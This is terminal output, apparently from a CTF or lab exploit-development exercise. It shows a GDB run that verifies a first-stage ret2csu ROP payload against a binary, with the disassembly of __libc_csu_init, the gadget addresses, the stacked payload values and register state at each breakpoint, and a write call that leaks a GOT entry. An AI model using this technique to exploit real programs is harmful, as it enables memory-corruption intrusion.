@@ -1,0 +1,93 @@
+$ bash tools/verify_gdb.sh
+[gen] /tmp/stage1_gdb.bin 264 bytes, r15=0xdeadbeef00000001
+
+===== 1) __libc_csu_init 完整反汇编 =====
+Dump of assembler code for function __libc_csu_init:
+   0x00000000004005c0 <+0>:	push   r15
+   0x00000000004005c2 <+2>:	push   r14
+   0x00000000004005c4 <+4>:	mov    r15d,edi
+   0x00000000004005c7 <+7>:	push   r13
+   0x00000000004005c9 <+9>:	push   r12
+   0x00000000004005cb <+11>:	lea    r12,[rip+0x20083e]        # 0x600e10
+   0x00000000004005d2 <+18>:	push   rbp
+   0x00000000004005d3 <+19>:	lea    rbp,[rip+0x20083e]        # 0x600e18
+   0x00000000004005da <+26>:	push   rbx
+   0x00000000004005db <+27>:	mov    r14,rsi
+   0x00000000004005de <+30>:	mov    r13,rdx
+   0x00000000004005e1 <+33>:	sub    rbp,r12
+   0x00000000004005e4 <+36>:	sub    rsp,0x8
+   0x00000000004005e8 <+40>:	sar    rbp,0x3
+   0x00000000004005ec <+44>:	call   0x400400 <_init>
+   0x00000000004005f1 <+49>:	test   rbp,rbp
+   0x00000000004005f4 <+52>:	je     0x400616 <__libc_csu_init+86>
+   0x00000000004005f6 <+54>:	xor    ebx,ebx
+   0x00000000004005f8 <+56>:	nop    DWORD PTR [rax+rax*1+0x0]
+   0x0000000000400600 <+64>:	mov    rdx,r13
+   0x0000000000400603 <+67>:	mov    rsi,r14
+   0x0000000000400606 <+70>:	mov    edi,r15d
+   0x0000000000400609 <+73>:	call   QWORD PTR [r12+rbx*8]
+   0x000000000040060d <+77>:	add    rbx,0x1
+   0x0000000000400611 <+81>:	cmp    rbx,rbp
+   0x0000000000400614 <+84>:	jne    0x400600 <__libc_csu_init+64>
+   0x0000000000400616 <+86>:	add    rsp,0x8
+   0x000000000040061a <+90>:	pop    rbx
+   0x000000000040061b <+91>:	pop    rbp
+   0x000000000040061c <+92>:	pop    r12
+   0x000000000040061e <+94>:	pop    r13
+   0x0000000000400620 <+96>:	pop    r14
+   0x0000000000400622 <+98>:	pop    r15
+   0x0000000000400624 <+100>:	ret    
+End of assembler dump.
+
+===== 2) 两个 gadget 入口的逐条指令 =====
+   0x400600 <__libc_csu_init+64>:	mov    rdx,r13
+   0x400603 <__libc_csu_init+67>:	mov    rsi,r14
+   0x400606 <__libc_csu_init+70>:	mov    edi,r15d
+   0x400609 <__libc_csu_init+73>:	call   QWORD PTR [r12+rbx*8]
+   0x40060d <__libc_csu_init+77>:	add    rbx,0x1
+   0x40061a <__libc_csu_init+90>:	pop    rbx
+   0x40061b <__libc_csu_init+91>:	pop    rbp
+   0x40061c <__libc_csu_init+92>:	pop    r12
+   0x40061e <__libc_csu_init+94>:	pop    r13
+   0x400620 <__libc_csu_init+96>:	pop    r14
+   0x400622 <__libc_csu_init+98>:	pop    r15
+   0x400624 <__libc_csu_init+100>:	ret    
+
+===== 3) 运行第一阶段 payload, 在关键位置打印寄存器 =====
+Breakpoint 1 at 0x40061a
+Breakpoint 2 at 0x400600
+Breakpoint 3 at 0x400609
+Breakpoint 4 at 0x40060d
+Breakpoint 5 at 0x400614
+Breakpoint 6 at 0x400616
+Breakpoint 7 at 0x400624
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+
+[0x40061a] pop 段入口(执行 6 次 pop 前): rsp=0x7fffffffdff0
+  栈上依次为 rbx,rbp,r12,r13,r14,r15,ret:
+0x7fffffffdff0:	0x0000000000000000	0x0000000000000001
+0x7fffffffe000:	0x0000000000601018	0x0000000000000008
+0x7fffffffe010:	0x0000000000601018	0xdeadbeef00000001
+0x7fffffffe020:	0x0000000000400600	0x4343434343434343
+
+[0x400600] call 段入口(6 次 pop 之后): rbx=0 rbp=0x1 r12=0x601018 r13=0x8 r14=0x601018 r15=0xdeadbeef00000001 rsp=0x7fffffffe028
+
+[0x400609] 即将 call: rdx=0x8 rsi=0x601018 rdi=0x1  (此时 r15=0xdeadbeef00000001, 高 32 位已被 mov edi,r15d 清零)
+
+[0x40060d] write 返回后: rbx=0 rbp=0x1
+
+[0x400614] cmp rbx,rbp 之后: rbx=0x1 rbp=0x1 ZF=1 (相等则 jne 不跳, 循环不重复)
+
+[0x400616] 收尾: add rsp,8 + 6 次 pop (共 0x38 字节), 当前 rsp=0x7fffffffe028
+
+[0x400624] 最终 ret 前: rsp=0x7fffffffe060, [rsp]=0x400587 -> 返回目标 main(0x400587)
+
+Program received signal SIGSEGV, Segmentation fault.
+0x00000000004005ba in main ()
+
+===== 4) 程序停止原因（第一阶段返回 main 后, main 再次 read 遇到 stdin EOF, 最终在垃圾 rbp 上崩溃, 属预期）=====
+	Using the running image of child Thread 0x7ffff7fac740 (LWP 5858).
+Program stopped at 0x4005ba.
+It stopped with signal SIGSEGV, Segmentation fault.
+#0  0x00000000004005ba in main ()
